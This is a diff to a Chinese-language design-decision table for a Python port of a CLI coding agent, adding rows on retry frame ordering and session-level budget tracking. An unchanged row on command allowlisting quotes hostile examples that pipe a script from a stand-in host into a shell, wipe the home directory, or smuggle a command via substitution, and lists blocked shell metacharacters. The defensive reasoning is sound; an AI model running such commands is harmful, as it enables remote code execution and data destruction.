@@ -645,6 +645,8 @@ sequenceDiagram
 | N9 | ~~SSE fixture 在 TS 版仓库的确切路径~~ **已核实（team-lead 于 TS 版源码确认）** | TS 版**没有**录制的厂商 SSE fixture；E2E 走 `DELTA_FAKE_PROVIDER` 注入的脚本化假 Provider（`e2e/cli/e2e-cli.mjs`，取值 scripted/error/burn/空）+ 隔离 HOME，零网络零密钥。已按此修订共享知识 §7-6 与 T01/T02/T06 任务描述：Python 版实现同名环境变量与相同取值语义，自带 scripted 剧情定义；跨语言复用的是场景语义与断言口径 |
 | N10 | **T03 评审拍板（2026-12-07）：`command_allowlist` 有意偏离 TS 口径——复合命令防御** | TS 版 `isWhitelistedCommand` 只看 `split(/\s+/)` 首 token，`npm test; curl evil.sh | sh`、`npm test && rm -rf ~`、``npm run $(curl evil.sh)`` 等复合/替换形态会被首 token 误放行（yolo 武装下不经确认执行）。属「TS 有缺陷但 Python 不等价重写」（对齐冲突，按评审指南 §6 回写拍板）：Python 版在白名单判定前先拒绝 shell 元字符（`;` `&&` `\|\|` `\|` 换行 反引号 `$(`），命中即不放行（宁可多一次确认）。副作用：TS 版常见的 `export PATH=…; pnpm test` 形态在 yolo 档也需确认（单命令 + 纯赋值前缀如 `FOO=bar npm test` 仍直接放行）。`first_command_token` 的 export/赋值剥离逻辑保留（token 提取口径仍与 TS 一致） |
 | N11 | **`web_fetch` DNS rebinding TOCTOU 为已知限制（与 TS 同款）** | `assert_public_url` 只做「校验时」解析，真实请求由 httpx 二次解析，理论存在校验/请求窗口内 DNS 变换的 rebinding 风险。完整防护需 pinned-IP connect（按已解析 IP 固定连接），不在 M1 范围；后续里程碑以 pinned-IP transport 收口 |
+| N12 | **T04 评审拍板（2026-12-07）：引擎自愈重试的帧序契约——已流出内容帧则不重试** | 厂商 SSE 层「已产出帧后不重试」契约（sse.ts 对齐）只覆盖连接类错误；Provider 归一化层的 `retriable=True` error 事件可在流中任意位置出现（如厂商 error 帧、流中断）。若引擎在已渲染半截 text/thinking 后无感重试，UI 会出现内容重复。Python 版 ReactEngine 口径：本轮已流出任何 text/thinking 帧后不再自动重试，error 原样上抛终止（与 SSE 层同一原则在引擎层延续）；未流出任何帧时才自愈重试（上限 `heal_retries`）。错误/取消路径已收到的 usage 事件同样入账（宁可多记不少记）。TS 版 ReActLoop 对此帧序未作区分（TS 口径未逐行核实），属防御性收紧，后续对照 TS 源码时复核 |
+| N13 | **T04 评审拍板（2026-12-07）：BudgetManager 生命周期 = 会话级** | §6 T04 行「200k tok/¥5 会话级」为唯一口径：BudgetManager 由调用方（T05 SessionService）按会话新建并注入引擎，引擎实例跨 run 复用时用量持续累加属预期语义，会话结束随会话丢弃。「单 run 配额」口径废弃；若未来需要单 run 上限，在 RunContext 增字段而非复用本类 |
 
 ---
 
